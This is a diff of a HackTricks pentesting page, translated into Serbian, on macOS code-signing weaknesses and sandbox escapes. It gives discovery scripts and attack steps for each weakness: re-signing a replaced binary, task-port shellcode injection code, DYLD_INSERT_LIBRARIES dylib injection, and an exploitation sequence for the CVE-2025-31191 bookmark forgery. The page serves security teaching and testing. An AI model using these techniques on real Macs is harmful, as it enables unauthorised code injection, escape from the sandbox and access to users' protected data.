@@ -1,34 +1,37 @@
-# Slabosti Code Signing-a u macOS-u i Sandbox Escapes
+# <span class="translation-source-anchor" id="macos-code-signing-weaknesses--sandbox-escapes"></span>Slabosti potpisivanja koda u macOS-u i bekstva iz sandboxa
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Ad-Hoc Signed Binaries
+## <span class="translation-source-anchor" id="ad-hoc-signed-binaries"></span>Binarne datoteke potpisane ad-hoc potpisom
 
-### Osnovne informacije
+### <span class="translation-source-anchor" id="basic-information"></span>Osnovne informacije
 
-**Ad-hoc signing** (`CS_ADHOC`) kreira code signature bez **certificate chain-a**. I dalje se hash-uje potpisani code, pa validacija može da otkrije izmene, ali ne pruža identitet developera koji drugi component može da autentifikuje. Zamena i ponovno potpisivanje executable-a proizvodi drugačiji CodeDirectory/CDHash.<sup>[[1]](#references)[[4]](#references)</sup>
+**Ad-hoc potpisivanje** (`CS_ADHOC`) kreira potpis koda **bez lanca sertifikata**. Potpis i dalje sadrži heš potpisanog koda, pa validacija može da otkrije izmene, ali ne pruža identitet programera koji druga komponenta može da proveri. Zamenom i ponovnim potpisivanjem izvršne datoteke dobija se drugačiji CodeDirectory/CDHash.<sup>[[1]](#references)[[4]](#references)</sup>
 
-Na Apple Silicon Mac računarima, svi executable-i zahtevaju najmanje ad-hoc signature. To znači da ćete ad-hoc signatures pronaći u mnogim development alatima, Homebrew paketima i third-party utilities.
+Na Mac računarima sa Apple Silicon čipom, sve izvršne datoteke moraju imati najmanje ad-hoc potpis. Zato ćete ad-hoc potpise naći u mnogim razvojnim alatima, Homebrew paketima i uslužnim alatima trećih strana.
 
-### Zašto je ovo važno
+### <span class="translation-source-anchor" id="why-this-matters"></span>Zašto je ovo važno
 
-- **Nema proverljivog identiteta signera** — provere koje prihvataju samo path, ad-hoc status ili nepinovan identifier ne mogu da utvrde ko je proizveo binary.
-- Third-party ad-hoc binaries na **privilegovanim pozicijama** (FDA, daemons, helpers) predstavljaju high-priority targets kada je njihov file ili parent directory writable.
-- CDHash, designated-requirement ili requirement-backed TCC check **primećuje** zamenu. Path-based policy možda neće; proverite stvarni requirement i ponovo testirajte grant umesto da pretpostavite da preživljava re-signing.
+- **Nema identiteta potpisnika koji se može proveriti** — provere koje prihvataju samo putanju, ad-hoc status ili identifikator koji nije vezan za konkretnu vrednost ne mogu da utvrde ko je napravio binarnu datoteku.
+- Ad-hoc binarne datoteke trećih strana na **privilegovanim lokacijama** (FDA, demoni, pomoćni programi) prioritetne su mete ako je njihova datoteka ili nadređeni direktorijum moguće menjati.
+- Provera CDHash-a, designated-requirement-a ili TCC-a zasnovana na zahtevu **uočava** zamenu. Pravilo zasnovano na putanji možda je neće uočiti; proverite stvarni zahtev i ponovo testirajte dozvolu umesto da pretpostavite da ostaje važeća posle ponovnog potpisivanja.
 
-### Otkrivanje
+### <span class="translation-source-anchor" id="discovery"></span>Откривање
+
 ```bash
 # Find ad-hoc signed binaries
 find /usr/local /opt /Applications -type f -perm +111 -exec sh -c '
-flags=$(codesign -dvv "{}" 2>&1 | grep "CodeDirectory flags")
-echo "$flags" | grep -q "adhoc" && echo "AD-HOC: {}"
+  flags=$(codesign -dvv "{}" 2>&1 | grep "CodeDirectory flags")
+  echo "$flags" | grep -q "adhoc" && echo "AD-HOC: {}"
 ' \; 2>/dev/null
 
 # Check a specific binary
 codesign -dv --verbose=4 /path/to/binary 2>&1 | grep -E "Signature|flags|Authority"
 # Ad-hoc shows: "Signature=adhoc" and no Authority lines
 ```
-### Napad: Binary Replacement
+
+### <span class="translation-source-anchor" id="attack-binary-replacement"></span>Napad: zamena binarne datoteke
+
 ```bash
 # If an ad-hoc signed daemon binary is in a writable location:
 # 1. Check the binary's current capabilities
@@ -36,7 +39,7 @@ codesign -d --entitlements - /path/to/target 2>&1
 
 # 2. Note its TCC grants in the database
 sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
-"SELECT service, auth_value FROM access WHERE client LIKE '%target%';"
+  "SELECT service, auth_value FROM access WHERE client LIKE '%target%';"
 
 # 3. Replace the binary (if location is writable)
 cp /tmp/malicious-binary /path/to/target
@@ -47,24 +50,26 @@ codesign -s - /path/to/target
 # 5. Relaunch and verify the effective grant. It survives only when the
 #    authorization is path-based (or otherwise does not pin the old CDHash).
 ```
+
 ---
 
-## Procesi koji se mogu debagovati (get-task-allow)
+## <span class="translation-source-anchor" id="debuggable-processes-get-task-allow"></span>Procesi nad kojima je dozvoljeno otklanjanje grešaka (get-task-allow)
 
-### Osnovne informacije
+### <span class="translation-source-anchor" id="basic-information-1"></span>Osnovne informacije
 
-Entitlement **`com.apple.security.get-task-allow`** (ili zastavica **`CS_GET_TASK_ALLOW`**) omogućava ovlašćenom debuggeru da dobije task port procesa čak i kada bi Hardened Runtime to uobičajeno sprečio. Uspešan debugger može da čita memoriju, menja registre, inject-uje kod i kontroliše izvršavanje.<sup>[[3]](#references)</sup>
+Pravo **`com.apple.security.get-task-allow`** (ili zastavica `CS_GET_TASK_ALLOW`) omogućava ovlašćenom programu za otklanjanje grešaka da pribavi port zadatka procesa čak i kada bi Hardened Runtime to uobičajeno sprečio. Uspešan program za otklanjanje grešaka može da čita memoriju, menja registre, ubacuje kod i kontroliše izvršavanje.<sup>[[3]](#references)</sup>
 
-Ovo je namenjeno **isključivo development buildovima**. Međutim, neke binarne datoteke trećih strana isporučuju se sa ovim entitlementom u production okruženju.
+Ovo je predviđeno **samo za razvojne verzije**. Ipak, neke binarne datoteke trećih strana isporučuju se sa ovim pravom i u produkcionim verzijama.
 
 > [!CAUTION]
-> Production binarna datoteka sa `get-task-allow` predstavlja snažan exploitation primitive. `taskgated`, identitet pozivaoca, sandboxing, debugger entitlements i autorizacija za Developer Tools i dalje utiču na to da li određeni klijent može da dobije task port; testirajte i sa `lldb`/`debugserver` i sa predviđenim injectorom. Kada attachment uspe, inject-ovani kod se izvršava sa entitlementima cilja, TCC odobrenjima i bezbednosnim kontekstom.
+> Produkcijska binarna datoteka sa `get-task-allow` predstavlja moćnu osnovu za eksploataciju. `taskgated`, identitet pozivaoca, sandbox, prava programa za otklanjanje grešaka i ovlašćenje za Developer Tools i dalje utiču na to da li određeni klijent može da pribavi port zadatka; testirajte i sa `lldb`/`debugserver` i sa predviđenim programom za ubacivanje koda. Kada povezivanje uspe, ubačeni kod se izvršava sa pravima, TCC dozvolama i bezbednosnim kontekstom ciljnog procesa.
 
-### Otkrivanje
+### <span class="translation-source-anchor" id="discovery-1"></span>Откривање
+
 ```bash
 # Find debuggable binaries
 find /Applications /usr/local -type f -perm +111 -exec sh -c '
-codesign -d --entitlements - "{}" 2>&1 | grep -q "get-task-allow.*true" && echo "DEBUGGABLE: {}"
+  codesign -d --entitlements - "{}" 2>&1 | grep -q "get-task-allow.*true" && echo "DEBUGGABLE: {}"
 ' \; 2>/dev/null
 
 # Using the scanner
@@ -75,7 +80,9 @@ JOIN capabilities c ON ec.capability_id = c.id
 WHERE c.name = 'get_task_allow_signature'
 ORDER BY e.privileged DESC;"
 ```
-### Napad: Task Port Injection
+
+### <span class="translation-source-anchor" id="attack-task-port-injection"></span>Napad: ubacivanje koda preko porta zadatka
+
 ```c
 #include <mach/mach.h>
 #include <mach/mach_vm.h>
@@ -85,45 +92,47 @@ mach_port_t task;
 kern_return_t kr = task_for_pid(mach_task_self(), target_pid, &task);
 
 if (kr == KERN_SUCCESS) {
-// Allocate memory in target process
-mach_vm_address_t addr = 0;
-mach_vm_allocate(task, &addr, shellcode_size, VM_FLAGS_ANYWHERE);
-
-// Write shellcode into target
-mach_vm_write(task, addr, (vm_offset_t)shellcode, shellcode_size);
-
-// Make it executable
-mach_vm_protect(task, addr, shellcode_size, FALSE,
-VM_PROT_READ | VM_PROT_EXECUTE);
-
-// Create a remote thread to execute the shellcode
-// The shellcode runs with ALL of the target's entitlements and TCC grants
+    // Allocate memory in target process
+    mach_vm_address_t addr = 0;
+    mach_vm_allocate(task, &addr, shellcode_size, VM_FLAGS_ANYWHERE);
+    
+    // Write shellcode into target
+    mach_vm_write(task, addr, (vm_offset_t)shellcode, shellcode_size);
+    
+    // Make it executable
+    mach_vm_protect(task, addr, shellcode_size, FALSE,
+                    VM_PROT_READ | VM_PROT_EXECUTE);
+    
+    // Create a remote thread to execute the shellcode
+    // The shellcode runs with ALL of the target's entitlements and TCC grants
 }
 ```
+
 ---
 
-## Bez validacije biblioteka + DYLD okruženje
+## <span class="translation-source-anchor" id="no-library-validation--dyld-environment"></span>Bez provere biblioteka i uz DYLD okruženje
 
-### Uklanjanje validacije biblioteka tokom izvršavanja
+### <span class="translation-source-anchor" id="runtime-library-validation-clearing"></span>Uklanjanje validacije biblioteka tokom izvršavanja
 
-Privatni entitlement **`com.apple.private.security.clear-library-validation`** ne onemogućava library validation pri pokretanju procesa. Umesto toga, procesu omogućava da tokom izvršavanja pozove `csops(..., CS_OPS_CLEAR_LV, ...)` nad samim sobom. XNU tada uklanja `CS_REQUIRE_LV | CS_FORCED_LV`, pod uslovom da pozivalac ima entitlement i ispunjava dodatne provere handlera. Posledično, proces može postati pogodna meta za library injection tek nakon što dođe do code path-a koji uklanja library validation.<sup>[[4]](#references)[[5]](#references)</sup>
+Privatno pravo **`com.apple.private.security.clear-library-validation`** ne onemogućava validaciju biblioteka pri pokretanju procesa. Umesto toga, ono omogućava procesu da tokom izvršavanja pozove `csops(..., CS_OPS_CLEAR_LV, ...)` nad samim sobom. XNU zatim uklanja `CS_REQUIRE_LV | CS_FORCED_LV`, pod uslovom da pozivalac ima to pravo i ispunjava dodatne provere rukovaoca. Zbog toga proces može postati pogodna meta za ubacivanje biblioteka tek kada stigne do putanje koda koja uklanja validaciju biblioteka.<sup>[[4]](#references)[[5]](#references)</sup>
 
-### Opasna kombinacija
+### <span class="translation-source-anchor" id="the-deadly-combination"></span>Kobna kombinacija
 
-Kada binarni fajl ima **oba**:<sup>[[3]](#references)</sup>
-- `com.apple.security.cs.disable-library-validation` (učitava bilo koji dylib)
-- `com.apple.security.cs.allow-dyld-environment-variables` (prihvata DYLD env varijable)
+Kada binarna datoteka ima **oba**:<sup>[[3]](#references)</sup>
+- `com.apple.security.cs.disable-library-validation` (učitava bilo koju dylib biblioteku)
+- `com.apple.security.cs.allow-dyld-environment-variables` (prihvata DYLD promenljive okruženja)
 
-Ovo je visokovredna kombinacija za code injection, jer Hardened Runtime dozvoljava i nepouzdanu biblioteku i DYLD env varijablu. Launch context i dalje može ukloniti DYLD varijable (na primer, kod zaštićenih ili privilegovanih execution path-ova), zato proverite tačnu invocation umesto da entitlement par smatrate bezuslovnim.
+Ovo je visokovredna kombinacija za ubacivanje koda, jer Hardened Runtime dozvoljava i nepouzdanu biblioteku i DYLD promenljivu okruženja. Kontekst pokretanja i dalje može da ukloni DYLD promenljive (na primer, kod zaštićenih ili privilegovanih putanja izvršavanja), zato proverite tačan način pozivanja umesto da pretpostavite da je par prava bezuslovno dovoljan.
 
-### Otkrivanje
+### <span class="translation-source-anchor" id="discovery-2"></span>Откривање
+
 ```bash
 # Find binaries with the deadly combo
 find /Applications -type f -perm +111 -exec sh -c '
-ents=$(codesign -d --entitlements - "{}" 2>&1)
-echo "$ents" | grep -q "disable-library-validation.*true" && \
-echo "$ents" | grep -q "allow-dyld-environment.*true" && \
-echo "INJECTABLE: {}"
+  ents=$(codesign -d --entitlements - "{}" 2>&1)
+  echo "$ents" | grep -q "disable-library-validation.*true" && \
+  echo "$ents" | grep -q "allow-dyld-environment.*true" && \
+  echo "INJECTABLE: {}"
 ' \; 2>/dev/null
 
 # Using the scanner (both flags)
@@ -132,7 +141,9 @@ SELECT path, privileged, tccPermsStr FROM executables
 WHERE noLibVal = 1 AND allowDyldEnv = 1
 ORDER BY privileged DESC;"
 ```
-### Napad: DYLD_INSERT_LIBRARIES Injection
+
+### <span class="translation-source-anchor" id="attack-dyld_insert_libraries-injection"></span>Napad: ubacivanje pomoću DYLD_INSERT_LIBRARIES
+
 ```bash
 # 1. Create the injection dylib
 cat > /tmp/inject.c << 'EOF'
@@ -142,19 +153,19 @@ cat > /tmp/inject.c << 'EOF'
 
 __attribute__((constructor))
 void injected(void) {
-// This runs BEFORE main() in the target's process
-// We inherit ALL of the target's:
-// - Entitlements
-// - TCC grants (camera, mic, FDA, etc.)
-// - Sandbox exceptions
-// - Mach port rights
-
-FILE *f = fopen("/tmp/injected_proof.txt", "w");
-fprintf(f, "Running as PID %d with target's privileges\n", getpid());
-fclose(f);
-
-// Example: if target has camera TCC, we can now capture video
-// Example: if target has FDA, we can read any file
+    // This runs BEFORE main() in the target's process
+    // We inherit ALL of the target's:
+    // - Entitlements
+    // - TCC grants (camera, mic, FDA, etc.)
+    // - Sandbox exceptions
+    // - Mach port rights
+    
+    FILE *f = fopen("/tmp/injected_proof.txt", "w");
+    fprintf(f, "Running as PID %d with target's privileges\n", getpid());
+    fclose(f);
+    
+    // Example: if target has camera TCC, we can now capture video
+    // Example: if target has FDA, we can read any file
 }
 EOF
 
@@ -167,61 +178,67 @@ DYLD_INSERT_LIBRARIES=/tmp/inject.dylib /path/to/noLibVal-dyldEnv-binary
 # 4. Verify injection
 cat /tmp/injected_proof.txt
 ```
+
 ---
 
-## Privremeni izuzeci Sandbox-a
+## <span class="translation-source-anchor" id="sandbox-temporary-exceptions"></span>Privremeni izuzeci u sandboxu
 
-### Kako slabe Sandbox
+### <span class="translation-source-anchor" id="how-they-weaken-the-sandbox"></span>Kako slabe sandbox
 
-Privremeni izuzeci Sandbox-a (`com.apple.security.temporary-exception.*`) prave otvore u App Sandbox-u:<sup>[[2]](#references)</sup>
+Privremeni izuzeci u sandboxu (`com.apple.security.temporary-exception.*`) prave rupe u App Sandboxu:<sup>[[2]](#references)</sup>
 
 | Izuzetak | Šta omogućava |
 |---|---|
 | `temporary-exception.mach-lookup.global-name` | Povezivanje sa sistemskim XPC/Mach servisima |
-| `temporary-exception.files.absolute-path.read-write` | Čitanje/upisivanje datoteka izvan kontejnera aplikacije |
-| `temporary-exception.iokit-user-client-class` | Otvaranje IOKit user-client veza |
-| `temporary-exception.shared-preference.read-only` | Čitanje preferencija drugih aplikacija |
-| `temporary-exception.files.home-relative-path.read-write` | Pristup putanjama relativnim u odnosu na `~` |
+| `temporary-exception.files.absolute-path.read-write` | Čitanje i pisanje datoteka izvan kontejnera aplikacije |
+| `temporary-exception.iokit-user-client-class` | Otvaranje korisničkih veza sa IOKit-om |
+| `temporary-exception.shared-preference.read-only` | Čitanje podešavanja drugih aplikacija |
+| `temporary-exception.files.home-relative-path.read-write` | Pristup putanjama u odnosu na `~` |
 
-### Mach-Lookup izuzeci = Primitive za Sandbox Escape
+### <span class="translation-source-anchor" id="mach-lookup-exceptions--sandbox-escape-primitive"></span>Mach-lookup izuzeci = primitiv za bekstvo iz sandboxa
 
-Najopasniji izuzetak je **mach-lookup** — omogućava aplikaciji u Sandbox-u da komunicira sa privilegovanim daemon-ima:
+Najopasniji izuzetak je **mach-lookup** — omogućava aplikaciji u sandboxu da komunicira sa privilegovanim demonima:
+
 ```bash
 # Find apps with mach-lookup exceptions
 find /Applications -name "*.app" -exec sh -c '
-binary="$1/Contents/MacOS/$(defaults read "$1/Contents/Info.plist" CFBundleExecutable 2>/dev/null)"
-[ -f "$binary" ] && {
-ents=$(codesign -d --entitlements - "$binary" 2>&1)
-echo "$ents" | grep -q "mach-lookup" && {
-count=$(echo "$ents" | grep -c "mach-lookup")
-echo "[$count exceptions] $(basename "$1")"
-}
-}
+  binary="$1/Contents/MacOS/$(defaults read "$1/Contents/Info.plist" CFBundleExecutable 2>/dev/null)"
+  [ -f "$binary" ] && {
+    ents=$(codesign -d --entitlements - "$binary" 2>&1)
+    echo "$ents" | grep -q "mach-lookup" && {
+      count=$(echo "$ents" | grep -c "mach-lookup")
+      echo "[$count exceptions] $(basename "$1")"
+    }
+  }
 ' _ {} \; 2>/dev/null | sort -rn
 ```
-### Attack: Sandbox Escape via Mach-Lookup
+
+### <span class="translation-source-anchor" id="attack-sandbox-escape-via-mach-lookup"></span>Napad: izlazak iz sandboxa preko Mach-lookup-a
+
 ```
 1. Compromise sandboxed app (renderer exploit, malicious document, etc.)
 2. Read entitlements to discover mach-lookup exceptions
 3. For each reachable service:
-a. Connect via NSXPCConnection
-b. Discover the service's protocol (class-dump, strings)
-c. Fuzz each exposed method
+   a. Connect via NSXPCConnection
+   b. Discover the service's protocol (class-dump, strings)
+   c. Fuzz each exposed method
 4. Find a vulnerability in a privileged daemon
 5. Exploit → code execution in the daemon's context (outside sandbox)
 ```
+
 ---
 
-## Provere potpisivanja koda nisu integritet XPC klijenta
+## <span class="translation-source-anchor" id="code-signing-checks-are-not-xpc-client-integrity"></span>Provere potpisivanja koda nisu isto što i integritet XPC klijenta
 
-XPC service može da autentifikuje konekciju izdvajanjem stanja potpisivanja koda iz svog audit tokena i prihvatanjem Apple **platform binary** ili klijenta koji ima `CS_REQUIRE_LV`/`CS_FORCED_LV`. Ove provere opisuju izvršni fajl i odabrane zastavice procesa; one ne dokazuju da trenutni adresni prostor sadrži isključivo pouzdan kod. Istraživanje ImageCapture services pokazalo je da je Apple binary podložan injektovanju, kao što je `/bin/ls`, mogao da učita napadačev dylib kroz `DYLD_INSERT_LIBRARIES` i zatim se poveže kao platform client. Naknadna provera zastavica za library-validation takođe je zaobiđena pre nego što je Apple izmenio service tako da zahteva svoj privatni authorization entitlement u macOS 15.<sup>[[6]](#references)</sup>
+XPC servis može da autentifikuje vezu tako što iz svog audit tokena izvuče stanje potpisivanja koda i prihvati Apple-ov **platformski binarni fajl** ili klijenta sa oznakom `CS_REQUIRE_LV`/`CS_FORCED_LV`. Ove provere opisuju izvršnu datoteku i odabrane oznake procesa; one ne dokazuju da trenutni adresni prostor sadrži isključivo pouzdan kod. Istraživanje ImageCapture servisa pokazalo je da injektabilni Apple-ov binarni fajl, kao što je `/bin/ls`, može da učita napadačevu dylib biblioteku preko promenljive `DYLD_INSERT_LIBRARIES`, a zatim da se poveže kao platformski klijent. Naknadna provera oznaka validacije biblioteka takođe je zaobiđena pre nego što je Apple promenio servis tako da u macOS-u 15 zahteva svoje privatno pravo za autorizaciju.<sup>[[6]](#references)</sup>
 
-### Offensive Audit Workflow
+### <span class="translation-source-anchor" id="offensive-audit-workflow"></span>Ofanzivni tok provere
 
-1. Obrnuti `listener:shouldAcceptNewConnection:` (ili odgovarajući low-level XPC handler) i identifikovati odluke zasnovane isključivo na `isPlatformBinary`, `kSecCodeInfoFlags`, `CS_PLATFORM_BINARY`, `CS_REQUIRE_LV` ili `CS_FORCED_LV`.
-2. Nabrojati Apple-signed clients koji mogu da komuniciraju kroz protokol, a zatim proveriti Hardened Runtime i entitlements. Sam platform signature nije dokaz da je DYLD injection blokiran.
-3. Testirati kandidata na **target macOS build**. Ako se constructor dylib učita, uspostaviti service connection iz tog constructora tako da audit token pripada prihvaćenom platform process.
-4. Ponovo testirati svaku vendor zakrpu: dodavanje još jedne promenljive process-status zastavice istoj authorization odluci možda neće ukloniti confused-deputy primitive.
+1. Obrnuto analizirajte `listener:shouldAcceptNewConnection:` (ili ekvivalentni XPC rukovalac nižeg nivoa) i utvrdite koje odluke se zasnivaju samo na `isPlatformBinary`, `kSecCodeInfoFlags`, `CS_PLATFORM_BINARY`, `CS_REQUIRE_LV` ili `CS_FORCED_LV`.
+2. Nabrojte klijente koje je potpisao Apple i koji mogu da komuniciraju preko protokola, a zatim proverite Hardened Runtime i prava. Sam platformski potpis nije dokaz da je DYLD injektovanje blokirano.
+3. Testirajte kandidata na **ciljnoj verziji macOS-a**. Ako se konstruktorska dylib biblioteka učita, uspostavite vezu sa servisom iz tog konstruktora kako bi audit token pripadao prihvaćenom platformskom procesu.
+4. Ponovo testirajte svaku zakrpu proizvođača: dodavanje još jedne promenljive oznake statusa procesa istoj odluci o autorizaciji možda neće ukloniti primitiv zbunjenog zamenika.
+
 ```bash
 # Static triage of the intended client
 codesign -dv --verbose=4 /bin/ls 2>&1 | grep -E 'flags=|Runtime Version|TeamIdentifier'
@@ -230,73 +247,77 @@ codesign -d --entitlements :- /bin/ls 2>/dev/null | plutil -p -
 # Dynamic check using the constructor dylib created earlier in this page
 DYLD_PRINT_LIBRARIES=1 DYLD_INSERT_LIBRARIES=/tmp/inject.dylib /bin/ls
 ```
+
 > [!NOTE]
-> Ponašanje DYLD-a, AMFI politika i provere na strani servisa menjaju se između izdanja macOS-a. Neuspeh na potpuno ažuriranom hostu ne dokazuje da je isti lanac neuspešan na ranjivom izdanju.
+> Ponašanje DYLD-a, AMFI pravila i provere na strani servisa menjaju se između izdanja macOS-a. Neuspeh na potpuno ažuriranom računaru ne dokazuje da isti lanac nije uspeo na ranjivom izdanju.
 
 ---
 
-## Security-Scoped Bookmark Forgery (CVE-2025-31191)
+## <span class="translation-source-anchor" id="security-scoped-bookmark-forgery-cve-2025-31191"></span>Krivotvorenje obeleživača sa ograničenim pristupom (CVE-2025-31191)
 
-Security-scoped bookmarks čuvaju izbor fajla korisnika između pokretanja aplikacije. Sandbox ekstenzija vezana je za pokretanje sistema, pa `ScopedBookmarkAgent` validira tu ekstenziju i kreira dugotrajni bookmark autentifikovan pomoću HMAC-a; kada aplikacija kasnije prosledi taj bookmark, agent ga validira i izdaje novu sandbox ekstenziju. Tajna za potpisivanje čuva se u login keychain-u, a ključ specifičan za aplikaciju izvodi se pomoću identifikatora bundle-a.<sup>[[7]](#references)</sup>
+Obeleživači sa ograničenim pristupom čuvaju korisnikov izbor datoteke između pokretanja aplikacije. Proširenje sandboxa vezano je za pokretanje sistema, pa ga `ScopedBookmarkAgent` proverava i pravi dugotrajni obeleživač autentifikovan pomoću HMAC-a; kada aplikacija kasnije predoči taj obeleživač, agent ga proverava i izdaje novo proširenje sandboxa. Tajna za potpisivanje čuva se u privešku za ključeve za prijavu, a ključ za svaku aplikaciju izvodi se pomoću identifikatora paketa.<sup>[[7]](#references)</sup>
 
-Na pogođenim sistemima, ACL keychain-a sprečavao je nepouzdani proces da **čita** tajnu `com.apple.scopedbookmarksagent.xpc`, ali nije sprečavao njeno brisanje. Kompromitovana sandbox aplikacija mogla je da zameni stavku poznatom tajnom i ACL-om pod kontrolom napadača, izvede HMAC ključ specifičan za aplikaciju, falsifikuje unose u bookmark plist-u kontejnera koji je moguće upisivati i zatraži od `ScopedBookmarkAgent` da ih zameni za ekstenzije za pristup fajlovima. Time je svaka sandbox aplikacija koja koristi security-scoped bookmarks postala potencijalni sandbox escape sa proizvoljnim pristupom fajlovima, bez dodatne interakcije sa biračem fajlova. Apple je rešio problem u bezbednosnim ažuriranjima od 31. marta 2025.<sup>[[7]](#references)</sup>
+Na pogođenim sistemima, ACL priveška za ključeve sprečavao je nepouzdan proces da **čita** tajnu `com.apple.scopedbookmarksagent.xpc`, ali nije sprečavao njeno brisanje. Kompromitovana aplikacija u sandboxu mogla je da zameni stavku poznatom tajnom i ACL-om pod kontrolom napadača, izvede HMAC ključ specifičan za aplikaciju, krivotvori zapise u plist datoteci obeleživača u upisivom kontejneru i zatraži od `ScopedBookmarkAgent` da ih zameni za proširenja koja omogućavaju pristup datotekama. Time je svaka aplikacija u sandboxu koja koristi obeleživače sa ograničenim pristupom mogla da postane sredstvo za izlazak iz sandboxa i proizvoljan pristup datotekama, bez dodatne interakcije sa biračem datoteka. Apple je ispravio problem bezbednosnim ažuriranjima od 31. marta 2025.<sup>[[7]](#references)</sup>
 
-### Trijaža i lanac napada
+### <span class="translation-source-anchor" id="triage-and-attack-chain"></span>Početna procena i lanac napada
+
 ```bash
 APP=/Applications/Target.app
 BIN="$APP/Contents/MacOS/$(/usr/libexec/PlistBuddy -c 'Print :CFBundleExecutable' \
-"$APP/Contents/Info.plist")"
+  "$APP/Contents/Info.plist")"
 
 # Identify apps that can persist app- or document-scoped file access
 codesign -d --entitlements :- "$BIN" 2>/dev/null | plutil -p - | \
-grep -E 'com.apple.security.files.bookmarks.(app|document)-scope'
+  grep -E 'com.apple.security.files.bookmarks.(app|document)-scope'
 
 # Locate app-managed bookmark stores; names and schemas are application-specific
 find "$HOME/Library/Containers" -type f \
-\( -iname '*securebookmark*.plist' -o -iname '*securebookmarks*.plist' \) 2>/dev/null
+  \( -iname '*securebookmark*.plist' -o -iname '*securebookmarks*.plist' \) 2>/dev/null
 
 # Inspect metadata for the agent's generic-password item (normally not its secret)
 security find-generic-password -s com.apple.scopedbookmarksagent.xpc
 ```
-Sekvenca iskorišćavanja na ranjivom hostu je:
 
-1. Dobijanje izvršavanja koda unutar sandboxed aplikacije koja koristi persistent scoped bookmarks.
-2. Zamena signing item-a agenta u keychain-u poznatom tajnom vrednošću i permissive ACL-om.
-3. Izračunavanje `HMAC-SHA256(key=known_secret, data=bundle_id)` i falsifikovanje bookmark-a za korisnu putanju u bookmark store-u aplikacije sa dozvolom upisivanja.
-4. Pokretanje uobičajenog toka aplikacije za rešavanje bookmark-a, tako da `ScopedBookmarkAgent` vrati sandbox extension.
-5. Korišćenje novog pristupa datotekama za prepisivanje out-of-sandbox execution ili data target-a dostupnog tom korisniku.
+Redosled iskorišćavanja ranjivog računara je sledeći:
 
-Ovo je **patched-version technique**: koristite je za razumevanje granice poverenja i procenu unpatched sistema, a ne kao pretpostavku o aktuelnim izdanjima. Za aktuelno testiranje fokusirajte se na parsiranje bookmark-a, vezivanje identiteta, lifecycle keychain item-a i confused-deputy ponašanje povezano sa agentom.
+1. Ostvarite izvršavanje koda unutar aplikacije u sandboxu koja koristi trajne obeleživače sa ograničenim pristupom.
+2. Zamenite agentovu stavku za potpisivanje u Keychain-u poznatom tajnom vrednošću i permisivnom ACL listom.
+3. Izračunajte `HMAC-SHA256(key=known_secret, data=bundle_id)` i falsifikujte obeleživač za korisnu putanju u skladištu obeleživača aplikacije u koje može da se upisuje.
+4. Pokrenite uobičajeni put razrešavanja obeleživača u aplikaciji kako bi `ScopedBookmarkAgent` vratio sandbox ekstenziju.
+5. Iskoristite novostečeni pristup datotekama da biste prepisali izvršnu datoteku ili ciljnu datoteku sa podacima izvan sandboxa, dostupnu tom korisniku.
+
+Ovo je **tehnika za zakrpljene verzije**: koristite je da biste razumeli granicu poverenja i procenili nezakrpljene sisteme, a ne kao pretpostavku o aktuelnim izdanjima. Za aktuelno testiranje usredsredite se na parsiranje obeleživača, povezivanje identiteta, životni ciklus stavki u Keychain-u i ponašanje zbunjenog posrednika oko agenta.
 
 ---
 
-## Privatni Apple Entitlements
+## <span class="translation-source-anchor" id="private-apple-entitlements"></span>Privatna Apple ovlašćenja
 
-### Šta su
+### <span class="translation-source-anchor" id="what-they-are"></span>Šta su
 
-Entitlements sa prefiksom `com.apple.private.*` omogućavaju pristup **Apple-internim API-jima** koji nisu dokumentovani niti dostupni third-party developerima. Third-party binarije sa private entitlements dobijale su ih putem enterprise cert-a, MDM-a ili distribucije van App Store-a.
+Ovlašćenja sa prefiksom `com.apple.private.*` omogućavaju pristup **Apple-ovim internim API-jima** koji nisu dokumentovani niti dostupni nezavisnim programerima. Binarne datoteke trećih strana sa privatnim ovlašćenjima pribavile su ih putem poslovnog sertifikata, MDM-a ili distribucije van App Store-a.
 
-### Opasni Private Entitlements
+### <span class="translation-source-anchor" id="dangerous-private-entitlements"></span>Opasna privatna ovlašćenja
 
-| Entitlement | Mogućnost |
+| Ovlašćenje | Mogućnost |
 |---|---|
-| `com.apple.private.tcc.manager` | Potpuno čitanje/upis u TCC bazu podataka |
-| `com.apple.private.tcc.allow` | Pristup određenim TCC servisima |
-| `com.apple.private.security.no-sandbox` | Pokretanje bez sandbox-a |
-| `com.apple.private.iokit` | Direktan pristup IOKit driver-u |
-| `com.apple.private.kernel.\*` | Pristup kernel interfejsu |
-| `com.apple.private.xpc.launchd.job-label` | Registrovanje/upravljanje launchd job-ovima |
-| `com.apple.rootless.install` | Upis u SIP-om zaštićene putanje |
+| `com.apple.private.tcc.manager` | Potpuno čitanje i pisanje TCC baze podataka |
+| `com.apple.private.tcc.allow` | Pristup određenim TCC uslugama |
+| `com.apple.private.security.no-sandbox` | Pokretanje bez sandboxa |
+| `com.apple.private.iokit` | Direktan pristup IOKit upravljačkim programima |
+| `com.apple.private.kernel.\*` | Pristup interfejsu jezgra |
+| `com.apple.private.xpc.launchd.job-label` | Registrovanje i upravljanje launchd zadacima |
+| `com.apple.rootless.install` | Pisanje u putanje zaštićene SIP-om |
 
-### Otkrivanje
+### <span class="translation-source-anchor" id="discovery-3"></span>Откривање
+
 ```bash
 # Find third-party binaries with private entitlements
 find /Applications /usr/local -type f -perm +111 -exec sh -c '
-ents=$(codesign -d --entitlements - "{}" 2>&1)
-echo "$ents" | grep -q "com.apple.private" && {
-echo "=== {} ==="
-echo "$ents" | grep "com.apple.private" | head -10
-}
+  ents=$(codesign -d --entitlements - "{}" 2>&1)
+  echo "$ents" | grep -q "com.apple.private" && {
+    echo "=== {} ==="
+    echo "$ents" | grep "com.apple.private" | head -10
+  }
 ' \; 2>/dev/null
 
 # Using the scanner
@@ -305,15 +326,17 @@ SELECT path FROM executables
 WHERE privateEnts = 1 AND isAppleBin = 0
 ORDER BY privileged DESC;"
 ```
+
 ---
 
-## Prilagođeni Sandbox profili (SBPL)
+## <span class="translation-source-anchor" id="custom-sandbox-profiles-sbpl"></span>Prilagođeni sandbox profili (SBPL)
 
-### Šta su
+### <span class="translation-source-anchor" id="what-they-are-1"></span>Šta su
 
-Binarni fajlovi mogu sadržati **prilagođene Sandbox profile** napisane u SBPL-u (Seatbelt Profile Language). Ovi profili mogu biti restriktivniji ILI **permisivniji** od podrazumevanog App Sandbox-a.
